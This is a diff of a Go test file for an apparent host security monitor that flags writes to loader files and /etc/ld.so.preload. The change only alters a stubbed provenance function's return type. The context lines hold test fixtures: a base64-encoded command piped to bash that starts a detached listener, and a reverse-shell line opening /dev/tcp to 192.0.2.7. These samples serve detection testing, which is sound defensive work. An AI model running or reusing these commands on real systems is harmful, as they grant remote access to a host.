@@ -326,7 +326,7 @@ func TestSnapRefreshVouchesForUnitsOnly(t *testing.T) {
 
 func TestKnownLoaderIsCriticalWhoeverWroteIt(t *testing.T) {
 	disableSensitiveProvenanceForTest(t)
-	AncestryProvenance = func(uint32) string { return "ancestor is package manager" }
+	AncestryProvenance = func(uint32) (string, bool) { return "ancestor is package manager", false }
 	loader := "echo " + base64.StdEncoding.EncodeToString([]byte("/usr/bin/x --listen 0.0.0.0 --detach --quiet")) + " | base64 -d | bash\n"
 	reverseShell := "bash -c 'exec 5<>/dev/tcp/192.0.2.7/443'\n"
 	for path, content := range map[string]string{
@@ -455,7 +455,7 @@ func TestPreloadChangeIsNeverDemoted(t *testing.T) {
 	evidence := filepath.Join(t.TempDir(), "dpkg.log")
 	putFile(t, evidence, "")
 	pkgManagerLogs = []string{evidence}
-	AncestryProvenance = func(uint32) string { return "ancestor is package manager" }
+	AncestryProvenance = func(uint32) (string, bool) { return "ancestor is package manager", false }
 	const path = "/etc/ld.so.preload"
 	live, _ := EvaluateSensitiveFileWriteSnapshot(path, 0, 7, "dpkg", []byte("/usr/lib/x.so\n"), true)
 	later, _ := evaluateSensitiveWatchsetChange(path, "changed", []byte("/usr/lib/x.so\n"), true, false)
